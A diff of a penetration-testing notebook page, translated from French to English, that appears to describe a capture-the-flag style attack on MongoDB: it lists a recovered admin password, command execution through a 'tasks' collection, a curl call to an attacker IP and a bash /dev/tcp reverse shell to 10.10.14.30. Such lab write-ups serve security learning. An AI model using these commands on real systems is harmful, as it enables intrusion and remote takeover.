@@ -4,11 +4,11 @@ icon: database
 
 # MongoDB - 27017
 
-### Mongo Database Enumeration
+### MongoDB Enumeration
 
 <figure><img src="../.gitbook/assets/image (2901).png" alt=""><figcaption></figcaption></figure>
 
-Connexion à la base de données MongoDB (port 27017 ouvert) :
+Connect to the MongoDB database on port 27017:
 
 ```bash
 mongo
@@ -21,64 +21,62 @@ db.users.find()
 <figure><img src="../.gitbook/assets/{441FD16F-EA2F-475A-880B-885A5078D262}.png" alt="" width="563"><figcaption></figcaption></figure>
 
 * user: admin
-* password : IppsecSaysPleaseSubscribe
+* password: IppsecSaysPleaseSubscribe
 
 <figure><img src="../.gitbook/assets/{B0D869E1-98AD-45C8-A37A-0CD27A912A0D}.png" alt=""><figcaption></figcaption></figure>
 
-### Mongo DB RCE
+### MongoDB RCE
 
-Le script `app.js` exécute des commandes système provenant des documents MongoDB (via `doc.cmd`). Cela présente une vulnérabilité critique, car des commandes arbitraires peuvent être injectées et exécutées.
+The `app.js` script executes system commands from MongoDB documents through `doc.cmd`. This is a critical vulnerability because arbitrary commands can be injected and executed.
 
 <figure><img src="../.gitbook/assets/image (843).png" alt=""><figcaption></figcaption></figure>
 
-Pour confirmer que nous pouvons exécuter des commandes via MongoDB
+Confirm command execution through MongoDB.
 
-**Créer un serveur web local**
+**Create a local web server**
 
-Sur la machine attaquante, lancez un serveur web pour observer les requêtes :
+On the attacking machine, launch a web server to observe the requests:
 
 ```bash
 python3 -m http.server 80
 ```
 
-**Insérer une commande de test dans la collection `tasks`**
+**Insert a test command into the `tasks` collection**
 
-Dans MongoDB, insérez une commande qui effectue une requête HTTP vers votre machine attaquante
+In MongoDB, insert a command that makes an HTTP request to the attacking machine:
 
 ```bash
 db.tasks.insert({  cmd: "curl http://10.10.14.30"})
 ```
 
-**Observer les requêtes**
+**Observe requests**
 
-Si vous voyez une requête dans les logs du serveur web, cela confirme que les commandes sont exécutées.
+If you see a request in the web server logs, this confirms that the commands are executed.
 
 <figure><img src="../.gitbook/assets/image (844).png" alt=""><figcaption></figcaption></figure>
 
-on lance un revrselll
-
-on se met en ecoute port 443
+Set up a reverse shell and listen on port 443:
 
 ```bash
 nc -nlvp 443
 ```
 
-#### Lancer un Reverse Shell
+#### Launch a reverse shell
 
-**Configurer un écouteur sur le port 443** Sur la machine attaquante :
+**Configure a listener on port 443** On the attacking machine:
 
 ```bash
 nc -nlvp 443
 ```
 
-**Insérer une commande de reverse shell**
+**Insert a reverse shell command**
 
-Dans MongoDB, insérez une commande pour établir un reverse shell :
+In MongoDB, insert a command to establish a reverse shell:
 
 ```bash
 db.tasks.insert({  cmd: "bash -c 'bash -i >&/dev/tcp/10.10.14.30/443 0>&1'"})
 ```
 
-**Connexion réussie** Une fois la commande exécutée, vous obtenez un shell interactif sur la machine cible sous l'utilisateur **tom**.
+**Connection successful** Once the command is executed, you get an interactive shell on the target machine under user **tom**.
 
 <figure><img src="../.gitbook/assets/image (845).png" alt=""><figcaption></figcaption></figure>
